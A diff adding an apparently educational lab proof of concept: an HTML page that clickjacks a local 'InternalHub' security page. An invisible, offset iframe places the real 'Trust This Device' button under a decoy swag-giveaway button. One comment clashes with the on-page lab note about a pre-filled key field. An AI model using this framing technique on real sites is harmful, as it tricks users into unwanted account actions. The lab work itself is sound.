@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+<!--
+  web-labs :: 01-auth :: InternalHub (Boss) — Clickjacking PoC
+
+  Visually disguises the real /account/security page's "Trust This
+  Device" button as if it were a harmless "Claim your free Acme Corp
+  swag" page. The iframe is real and interactive — clicks land on the
+  actual InternalHub page underneath, not on this decoy.
+
+  To see it work in a real browser:
+    1. Visit http://localhost:8999/simulate-admin-security-visit first,
+       in the SAME browser, so you have an active admin session cookie.
+    2. Then open this file (served at /clickjack-poc.html) and click
+       the big "Claim Now" button.
+    3. You actually submitted the hidden "Trust This Device" form on
+       the real InternalHub page — not the decoy.
+
+  (The lab's curl-based solving path in README.md reproduces this same
+  server-side effect directly, without needing a real browser.)
+-->
+<html>
+<head>
+<meta charset="UTF-8">
+<title>Acme Corp — Employee Swag Giveaway!</title>
+<style>
+  body { font-family: 'Segoe UI', sans-serif; background: #f4f4f4; margin: 0; padding: 40px; }
+  .decoy { max-width: 480px; margin: 0 auto; text-align: center; }
+  .decoy h1 { color: #1f6feb; }
+  .decoy-button {
+    display: inline-block; padding: 16px 40px; background: #2ea043; color: white;
+    border: none; border-radius: 6px; font-size: 1.1em; font-weight: 600; cursor: pointer;
+  }
+  .frame-wrap {
+    position: relative; width: 340px; height: 44px; margin: 30px auto 0;
+  }
+  iframe {
+    position: absolute; top: -520px; left: -20px;
+    width: 700px; height: 900px;
+    opacity: 0.0; /* fully invisible — only the decoy button is seen */
+    border: none;
+    pointer-events: auto;
+  }
+  .decoy-button-visual {
+    position: absolute; top: 0; left: 0; width: 340px; height: 44px;
+    background: #2ea043; color: white; border-radius: 6px; display: flex;
+    align-items: center; justify-content: center; font-weight: 600; pointer-events: none;
+  }
+</style>
+</head>
+<body>
+  <div class="decoy">
+    <h1>🎁 Employee Swag Giveaway!</h1>
+    <p>Click below to claim your free Acme Corp hoodie. Limited stock!</p>
+
+    <div class="frame-wrap">
+      <!-- The hidden real form lives inside this iframe, positioned so the
+           genuine "Trust This Device" button lands exactly under the
+           visible decoy "Claim Now" label above. The preferred_key field
+           is pre-filled by the attacker so they know the resulting
+           device key in advance. -->
+      <iframe src="http://localhost:8999/account/security"></iframe>
+      <div class="decoy-button-visual">Claim Now →</div>
+    </div>
+
+    <p style="color:#888; font-size:0.8em; margin-top:24px;">
+      (Lab note: in this demo the framed page's "Trust This Device" form
+      has no hidden key field pre-filled — for the curl walkthrough, POST
+      /account/security/trust-device directly with your own preferred_key
+      instead. This file exists to show the visual attack, not to be the
+      graded path.)
+    </p>
+  </div>
+</body>
+</html>
